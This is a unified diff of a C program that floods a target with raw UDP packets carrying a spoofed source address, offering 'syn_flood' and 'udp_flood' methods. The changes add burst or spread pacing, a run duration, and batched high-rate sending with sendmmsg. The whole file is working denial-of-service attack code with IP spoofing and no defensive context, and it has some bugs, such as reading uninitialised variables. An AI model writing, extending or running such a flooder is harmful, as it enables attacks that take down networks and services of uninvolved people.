@@ -1,3 +1,4 @@
+#define _GNU_SOURCE
 #include <errno.h>
 #include <stdint.h>
 #include <stdio.h>
@@ -14,8 +15,7 @@
 #include <time.h>
 
 
-
-struct p_ip {
+struct ip_storage {
     int family;  
     union {
         struct in_addr  v4;
@@ -23,17 +23,30 @@ struct p_ip {
     };
 };
 
+struct target_socket {
+    socklen_t sock_len;
+    struct sockaddr_storage sockaddr;
+    unsigned int port;
+} typedef target_socket;
+
 enum method {
     SYN_FLOOD,
     UDP_FLOOD
-};
+} typedef method;
+
+enum pacing {
+    BURST,
+    SPREAD
+} typedef pacing;
+
 
 struct options {
-    struct p_ip target;
-    enum method method;
-    unsigned int port;
+    struct target_socket target;
+    method method;
+    pacing pacing;
     unsigned long rate;
-    struct p_ip reflect;
+    unsigned long duration;
+    struct ip_storage reflect;
 } typedef options;
 
 
@@ -56,9 +69,7 @@ struct ip build_ip_header(uint data_size) {
     ip_header.ip_p = IPPROTO_UDP;
     ip_header.ip_sum = 0; // let kernel fill in
     ip_header.ip_src = opts.reflect.v4; // random address
-    ip_header.ip_dst = opts.target.v4;
-    
-
+    ip_header.ip_dst = ((struct sockaddr_in *)&opts.target.sockaddr)->sin_addr;
     return ip_header;
 };
 
@@ -68,8 +79,8 @@ struct udphdr build_udp_header(uint data_size) {
     struct udphdr udp_header;
 
     udp_header.check = 0; // dont care about checksum
-    udp_header.dest = htons(6767);
-    udp_header.source = htons(opts.port);
+    udp_header.dest = htons(opts.target.port);
+    udp_header.source = htons(6666);
     udp_header.len = htons(8 + data_size); // minimum size
 
     return udp_header;
@@ -89,7 +100,7 @@ void fill_random_bytes(uint8_t *buf, size_t len) {
 
 void display_options() {
     char target[INET6_ADDRSTRLEN], reflect[INET6_ADDRSTRLEN];
-    if (inet_ntop(opts.target.family, opts.target.family == AF_INET ? (void *)&opts.target.v4 : (void *)&opts.target.v6, target, INET6_ADDRSTRLEN) == NULL) {
+    if (inet_ntop(opts.target.sockaddr.ss_family, opts.target.sockaddr.ss_family == AF_INET ? (void *)&((struct sockaddr_in *)&opts.target.sockaddr)->sin_addr :(void *)&((struct sockaddr_in6 *)&opts.target.sockaddr)->sin6_addr, target, INET6_ADDRSTRLEN) == NULL) {
 	perror("Error Printing Options, inet_ntop");
 	return;
     }
@@ -103,15 +114,22 @@ void display_options() {
 
     printf("Target: %s\n", target);
     printf("Method: %s\n", opts.method == SYN_FLOOD ? "syn_flood" : "udp_flood");
-    printf("Port: %i\n", opts.port);
+    printf("Port: %i\n", opts.target.port);
     printf("Rate: %lu\n", opts.rate);
+    printf("Pacing: %s\n", opts.pacing == BURST ? "Burst" : "Spread");
     printf("Reflect IP: %s\n", opts.reflect.family == 0 ? "Not Enabled" : reflect);
 
 
 }
 
+
+// args: -t --target [ip (string)] -m --method [string] -p --port [u32] -P --pacing [string] -r --rate [u64 (packets/s)] -R --reflect [ip (string)] -d --duration [u64 (secs)]
+// duration == 0 means run until stopped
 void parse_arguments(int argc, char **argv) {
-    int c;
+    int c, status, port;
+    struct addrinfo hints = {0};
+    struct addrinfo *res;
+    char * ipaddr;
 
     while (1) {
 	int option_index = 0;
@@ -119,29 +137,50 @@ void parse_arguments(int argc, char **argv) {
 	    {"target", required_argument, NULL, 't'},
 	    {"method", required_argument, NULL, 'm'},
 	    {"port", required_argument, NULL, 'p'},
+	    {"pacing", required_argument, NULL, 'P'},
 	    {"rate", required_argument, NULL, 'r'},
 	    {"reflect", required_argument, NULL, 'R'},
+	    {"duration", required_argument, NULL, 'd'},
 	    {NULL, 0, NULL, 0}
 	};
-	c = getopt_long(argc, argv, ":t:m:p:r:R:", long_options, &option_index);
+	c = getopt_long(argc, argv, ":t:m:p:P:r:R:d:", long_options, &option_index);
 	if (c == -1) {
-	    if (opts.target.family == 0 || opts.port == 0 || opts.reflect.family == 0) {
-		printf("Please supply a target and port");
+	    if (*ipaddr == '\0' || opts.reflect.family == 0 || port == 0) {
+		printf("Please supply a target and port\n");
 		exit(EXIT_FAILURE);
 	    }
+
+	    hints.ai_family = AF_UNSPEC;
+	    hints.ai_socktype = SOCK_RAW;
+	    hints.ai_flags = AI_NUMERICHOST;
+	    char portstr[6];
+	    snprintf(portstr, sizeof(portstr), "%i", port);
+	    status = getaddrinfo(ipaddr, NULL, &hints, &res);
+	    if (status != 0) {
+		printf("getaddrinfo: %s\n", gai_strerror(status));
+		exit(EXIT_FAILURE);
+	    }
+
+	    memcpy(&opts.target.sockaddr, res->ai_addr, res->ai_addrlen);
+	    opts.target.sock_len = res->ai_addrlen;
+	    opts.target.port = port;
+	    freeaddrinfo(res);
+
 	    break;
 	}
 
 	switch (c) {
 	    case 't': {
-		if (inet_pton(AF_INET, optarg, &opts.target.v4) == 1) {
-		    opts.target.family = AF_INET;
-		} else if (inet_pton(AF_INET6, optarg, &opts.target.v6) == 1) {
-		    opts.target.family = AF_INET6;
+		ipaddr = optarg;
+		/*
+		if (inet_pton(AF_INET, optarg, &((struct sockaddr_in *)&opts.target)->sin_addr) == 1) {
+		    opts.target.ss_family = AF_INET;
+		} else if (inet_pton(AF_INET6, optarg, &((struct sockaddr_in6 *)&opts.target)->sin6_addr) == 1) {
+		    opts.target.ss_family = AF_INET6;
 		} else {
 		    printf("Invalid target IP\n");
 		    exit(EXIT_FAILURE);
-		}
+		}*/
 		break;
 	    }
 	    case 'm': {
@@ -150,7 +189,7 @@ void parse_arguments(int argc, char **argv) {
 		} else if (strncmp(optarg, "udp_flood", 9) == 0) {
 		    opts.method = UDP_FLOOD;
 		} else {
-		    printf("Invalid method\n");
+		    printf("Invalid Method\n");
 		    exit(EXIT_FAILURE);
 		}
 		break;
@@ -158,12 +197,23 @@ void parse_arguments(int argc, char **argv) {
 	    case 'p': {
 		errno = 0;
 		char *end;
-		long port = strtol(optarg, &end, 10);
-		if (*end != '\0' || end == optarg || errno == ERANGE || port < 1 || port > 65535) {
-		    printf("Invalid Port Number");
+		long port_t = strtol(optarg, &end, 10);
+		if (*end != '\0' || end == optarg || errno == ERANGE || port_t < 1 || port_t > 65535) {
+		    printf("Invalid Port Number\n");
 		    exit(EXIT_FAILURE);
 		};
-		opts.port = (unsigned int)port;
+		port = (unsigned int)port_t;
+		break;
+	    }
+	    case 'P': {
+		if (strncmp(optarg, "burst", 9) == 0) {
+		    opts.pacing = BURST;
+		} else if (strncmp(optarg, "spread", 9) == 0) {
+		    opts.pacing = SPREAD;
+		} else {
+		    printf("Invalid Pacing\n");
+		    exit(EXIT_FAILURE);
+		}
 		break;
 	    }
 	    case 'r': {
@@ -171,7 +221,7 @@ void parse_arguments(int argc, char **argv) {
 		char *end;
 		long rate = strtol(optarg, &end, 10);
 		if (*end != '\0' || end == optarg || errno == ERANGE || rate < 1) {
-		    printf("Invalid Rate");
+		    printf("Invalid Rate\n");
 		    exit(EXIT_FAILURE);
 		}
 		opts.rate = (unsigned long)rate;
@@ -186,6 +236,17 @@ void parse_arguments(int argc, char **argv) {
 		    printf("Invalid reflect IP\n");
 		    exit(EXIT_FAILURE);
 		}
+		break;
+	    }
+	    case 'd': {
+		errno = 0;
+		char *end;
+		long duration = strtol(optarg, &end, 10);
+		if (*end != '\0' || end == optarg || errno == ERANGE || duration < 0) {
+		    printf("Invalid Duration\n");
+		    exit(EXIT_FAILURE);
+		}
+		opts.duration = (unsigned long)duration;
 		break;
 	    }
 	    case '?': {
@@ -214,49 +275,88 @@ void parse_arguments(int argc, char **argv) {
 
 }
 
-// args: -t --target [ip (string)] -m --method [string] -p --port [u32] -r --rate [u64] -R --reflect [ip (string)] 
+
 
 int main(int argc, char **argv) {
-    srand(time(NULL));
-    int raw_sock;
 
+    srand(time(NULL));
     parse_arguments(argc, argv);
-    
     display_options();
 
-
-
-
+    int raw_sock;
     if ((raw_sock = socket(AF_INET, SOCK_RAW, IPPROTO_RAW)) < 0) {
 	perror("socket");
 	exit(EXIT_FAILURE);
     };
 
-    struct sockaddr_in dst_sock = {
-	.sin_family = AF_INET,
-	.sin_port = opts.port,
-	.sin_addr = opts.target.v4
-    };
 
+    int BATCH_SIZE = opts.rate < 100 ? opts.rate : 100;
+    long total_packets_sent = 0;
+    double batch_interval_sec = (double)BATCH_SIZE / opts.rate;
 
+    struct timespec start, end, ts, next;
 
-
-
-    struct timespec start, end;
+    struct mmsghdr msgs[BATCH_SIZE];
+    struct iovec iov[BATCH_SIZE];
+    uint8_t packets[BATCH_SIZE][sizeof(struct udphdr) + sizeof(struct ip) + 50];
 
     clock_gettime(CLOCK_MONOTONIC, &start);
-    for (int idx = 0; idx < opts.rate; idx++) { 
-	int rand_data_size = rand_between(5, 50);
-	struct ip ip_header = build_ip_header(rand_data_size);
-	struct udphdr udp_header = build_udp_header(rand_data_size);
+    next = start;
+
+    while (1) {
+        clock_gettime(CLOCK_MONOTONIC, &end);
+	double elapsed = (end.tv_sec  - start.tv_sec) + (end.tv_nsec - start.tv_nsec) / 1e9;
+	if (elapsed > opts.duration) {
+		break;
+	}
 
 
 
-	uint8_t packet[sizeof(struct udphdr) + sizeof(struct ip) + rand_data_size];
-	memcpy(packet, &ip_header, sizeof(struct ip));
-	memcpy(packet +sizeof(struct ip), &udp_header, sizeof(udp_header));
-	fill_random_bytes(packet + sizeof(struct ip) + sizeof(struct udphdr), rand_data_size);
-	int n = sendto(raw_sock, packet, ntohs(ip_header.ip_len), 0, (struct sockaddr *)&dst_sock, sizeof(dst_sock));
+
+	memset(msgs, 0, sizeof(msgs));
+	memset(iov, 0, sizeof(iov));
+	memset(packets, 0, sizeof(packets));
+	for (int i = 0; i < BATCH_SIZE; i++) {
+
+	    int rand_data_size = rand_between(5, 50);
+	    struct ip ip_header = build_ip_header(rand_data_size);
+	    struct udphdr udp_header = build_udp_header(rand_data_size);
+
+
+	    memcpy(packets[i], &ip_header, sizeof(struct ip));
+	    memcpy(packets[i] + sizeof(struct ip), &udp_header, sizeof(udp_header));
+	    fill_random_bytes(packets[i] + sizeof(struct ip) + sizeof(struct udphdr), rand_data_size);
+	    iov[i].iov_base = packets[i];
+	    iov[i].iov_len = sizeof(struct ip) + sizeof(struct udphdr) + rand_data_size; 
+	    msgs[i].msg_hdr.msg_name = (struct sockaddr *)&opts.target.sockaddr;
+	    msgs[i].msg_hdr.msg_namelen = opts.target.sock_len;
+	    msgs[i].msg_hdr.msg_iov = &iov[i];      // pointer to buffer
+	    msgs[i].msg_hdr.msg_iovlen = 1;
+	    msgs[i].msg_hdr.msg_control = NULL;
+	    msgs[i].msg_hdr.msg_controllen = 0;
+	    msgs[i].msg_hdr.msg_flags = 0;
+	}
+	int sent = sendmmsg(raw_sock, msgs, BATCH_SIZE, 0);
+	if (sent == -1) {
+	    perror("sendmmsg");
+	} else {
+	    total_packets_sent += sent;
+	}
+
+	
+	//int n = sendto(raw_sock, packet, ntohs(ip_header.ip_len), 0, (struct sockaddr *)&opts.target.sockaddr, opts.target.sock_len);
+
+
+	// compute next batch absolute time
+	long ns = (long)(batch_interval_sec * 1e9);
+	next.tv_nsec += ns;
+	if (next.tv_nsec >= 1e9) {
+	    next.tv_sec += next.tv_nsec / 1000000000;
+	    next.tv_nsec %= 1000000000;
+	}
+
+	// sleep until that absolute time
+	clock_nanosleep(CLOCK_MONOTONIC, TIMER_ABSTIME, &next, NULL);
     }
 
     clock_gettime(CLOCK_MONOTONIC, &end);
@@ -266,40 +366,7 @@ int main(int argc, char **argv) {
     (end.tv_nsec - start.tv_nsec) / 1e9;
 
     printf("Elapsed time: %.6f seconds\n", elapsed);
-
-
-    /*int status, sockfd;
-    struct addrinfo hints;
-    struct addrinfo *info, *p;
-
-    memset(&hints, 0, sizeof hints);
-    hints.ai_family = AF_INET;
-    hints.ai_socktype = SOCK_STREAM;
-
-    status = getaddrinfo("127.0.0.1", "80", &hints, &info);
-
-    if (status != 0) {
-	printf("getaddrinfo: %s\n", gai_strerror(status));
-	exit(EXIT_FAILURE);
-    }
-
-    for (p = info; p != NULL; p = p->ai_next) {
-	int sockfd = socket(p->ai_family, p->ai_socktype, p->ai_protocol);
-	if (sockfd == -1) {
-	    perror("socket");
-	    continue;
-	}
-
-	if (connect(sockfd, p->ai_addr, p->ai_addrlen) == 0) {
-	    printf("good socket");
-	} else {
-	    perror("socket connect");
-	    exit(EXIT_FAILURE);
-	}
-	
-
-    }
-
-    freeaddrinfo(info); */
+    printf("Packet Send Target: %lu\n", opts.rate * opts.duration);
+    printf("Total Packets Sent: %lu\n", total_packets_sent);
 
 }
